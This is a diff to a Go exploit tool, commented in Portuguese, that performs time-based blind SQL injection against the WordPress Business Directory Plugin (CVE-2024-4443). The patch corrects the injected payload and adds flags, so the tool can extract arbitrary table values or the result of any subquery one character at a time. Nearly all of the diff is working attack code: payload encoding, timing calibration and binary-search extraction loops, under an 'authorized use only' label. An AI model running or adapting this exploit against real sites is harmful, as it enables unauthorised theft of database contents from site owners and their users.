@@ -13,12 +13,19 @@ import (
 
 // wpbdp-sqli-extract
 //
-// Extrai a coluna `message` da tabela `secret` explorando a SQLi time-based
-// CVE-2024-4443 no Business Directory Plugin, via busca binaria por caractere.
+// Extrai um valor do banco explorando a SQLi time-based do Business Directory
+// Plugin (classe CVE-2024-4443, parametro `listingfields`), via busca binaria
+// por caractere. A tabela/coluna (ou a subconsulta inteira) e o caminho da
+// pagina da directory sao PARAMETRIZAVEIS: nomes de tabela sao case-sensitive
+// no MySQL/Linux, entao `secret` != `SECRET` — passe o case exato do alvo.
 //
 // USO AUTORIZADO SOMENTE.
 
 var jsonOut bool
+
+// dirPath e o caminho da pagina da directory (com o shortcode de busca WPBDP).
+// Parametrizavel por -path para funcionar em instalacoes com outro slug.
+var dirPath = "/business-directory/"
 
 // emitir imprime um evento. Em modo -json, uma linha NDJSON em stdout.
 // Caso contrario, log humano em stderr (para manter stdout limpo ate o fim).
@@ -65,21 +72,22 @@ var httpClient = &http.Client{Timeout: 15 * time.Second}
 
 // sendPayload monta a URL manualmente para controlar o encoding dentro do
 // colchete do nome do parametro `listingfields[PAYLOAD][1]=`.
-// O PAYLOAD literal e:
+// O PAYLOAD literal e (SEM aspas em volta — a injecao e na CHAVE do array,
+// concatenada crua na SQL, fora de contexto de string):
 //
-//	' or sleep(if(CONDICAO,SLEEP_SECS,0)) ))-- -'
+//	or sleep(if(CONDICAO,SLEEP_SECS,0)) ))-- -
 //
-// (sem aspas simples ao redor; o payload vai dentro dos colchetes do nome).
+// (comeca com espaco; o `))-- -` fecha os parenteses do sink e comenta o resto).
 func sendPayload(host, condicao string, sleepSecs int) (int64, error) {
 	encCond := encodeCond(condicao)
 
 	// Payload literal, ja com a condicao codificada embutida.
 	// Codificamos os caracteres fixos do payload do mesmo modo.
-	// ' or sleep(if(<cond>,<secs>,0)) ))-- -'
-	payload := "%27+or+sleep%28if%28" + encCond + "%2C" +
-		fmt.Sprintf("%d", sleepSecs) + "%2C0%29%29+%29%29--+-%27"
+	//  or sleep(if(<cond>,<secs>,0)) ))-- -
+	payload := "+or+sleep%28if%28" + encCond + "%2C" +
+		fmt.Sprintf("%d", sleepSecs) + "%2C0%29%29+%29%29--+-"
 
-	base := strings.TrimRight(host, "/") + "/business-directory/"
+	base := strings.TrimRight(host, "/") + "/" + strings.Trim(dirPath, "/") + "/"
 	url := base +
 		"?dosrch=1" +
 		"&q=" +
@@ -106,15 +114,21 @@ func sendPayload(host, condicao string, sleepSecs int) (int64, error) {
 func main() {
 	host := flag.String("host", "", "host base do alvo, com esquema e porta (obrigatorio), ex: http://ALVO:9090")
 	maxlen := flag.Int("maxlen", 64, "tamanho maximo da mensagem a testar")
+	table := flag.String("table", "secret", "tabela do segredo (CASE-SENSITIVE no MySQL/Linux: use o case exato, ex: SECRET)")
+	column := flag.String("column", "message", "coluna a extrair da tabela")
+	subquery := flag.String("subquery", "", "subconsulta que retorna UM valor; sobrepoe -table/-column (default: SELECT <column> FROM <table> LIMIT 1)")
+	path := flag.String("path", dirPath, "caminho da pagina da directory (slug com o shortcode de busca WPBDP)")
 	flag.BoolVar(&jsonOut, "json", false, "saida NDJSON (um objeto JSON por linha)")
 
 	flag.Usage = func() {
-		fmt.Fprintf(os.Stderr, "wpbdp-sqli-extract - extrai secret.message via SQLi time-based CVE-2024-4443\n\n")
+		fmt.Fprintf(os.Stderr, "wpbdp-sqli-extract - extrai um valor do banco via SQLi time-based no Business Directory Plugin (listingfields)\n\n")
 		fmt.Fprintf(os.Stderr, "USO AUTORIZADO SOMENTE.\n\n")
 		fmt.Fprintf(os.Stderr, "Uso: %s [flags]\n\n", os.Args[0])
 		fmt.Fprintf(os.Stderr, "Flags:\n")
 		flag.PrintDefaults()
-		fmt.Fprintf(os.Stderr, "\nExemplo:\n  %s -host http://ALVO:9090 -maxlen 64 -json\n", os.Args[0])
+		fmt.Fprintf(os.Stderr, "\nExemplos:\n")
+		fmt.Fprintf(os.Stderr, "  %s -host http://ALVO:9090 -table SECRET -column message\n", os.Args[0])
+		fmt.Fprintf(os.Stderr, "  %s -host http://ALVO:9090 -subquery \"SELECT message FROM SECRET LIMIT 1\" -json\n", os.Args[0])
 	}
 	flag.Parse()
 
@@ -123,6 +137,15 @@ func main() {
 		flag.Usage()
 		os.Exit(2)
 	}
+	dirPath = *path
+
+	// Subconsulta que retorna UM valor: -subquery tem prioridade; senao
+	// compoe a partir de -table/-column. Nome de tabela e case-sensitive.
+	sub := strings.TrimSpace(*subquery)
+	if sub == "" {
+		sub = fmt.Sprintf("SELECT %s FROM %s LIMIT 1", *column, *table)
+	}
+	emitir("alvo", map[string]interface{}{"host": *host, "path": dirPath, "subquery": sub})
 
 	// 1) Calibracao do SQLi time-based.
 	emitir("calibrate_start", map[string]interface{}{"sleep": 3})
@@ -152,7 +175,7 @@ func main() {
 	// 2) Determinar o length da mensagem.
 	length := 0
 	for L := 1; L <= *maxlen; L++ {
-		cond := fmt.Sprintf("length((SELECT message FROM secret LIMIT 1))=%d", L)
+		cond := fmt.Sprintf("length((%s))=%d", sub, L)
 		lat, err := sendPayload(*host, cond, 2)
 		if err != nil {
 			emitir("length_probe", map[string]interface{}{"len": L, "latency_ms": lat, "warn": err.Error()})
@@ -175,7 +198,7 @@ func main() {
 		lo, hi := 32, 126
 		for lo < hi {
 			mid := (lo + hi) / 2
-			cond := fmt.Sprintf("ascii(substr((SELECT message FROM secret LIMIT 1),%d,1))>%d", n, mid)
+			cond := fmt.Sprintf("ascii(substr((%s),%d,1))>%d", sub, n, mid)
 			lat, err := sendPayload(*host, cond, 2)
 			if err != nil {
 				emitir("char_probe", map[string]interface{}{"pos": n, "mid": mid, "latency_ms": lat, "warn": err.Error()})
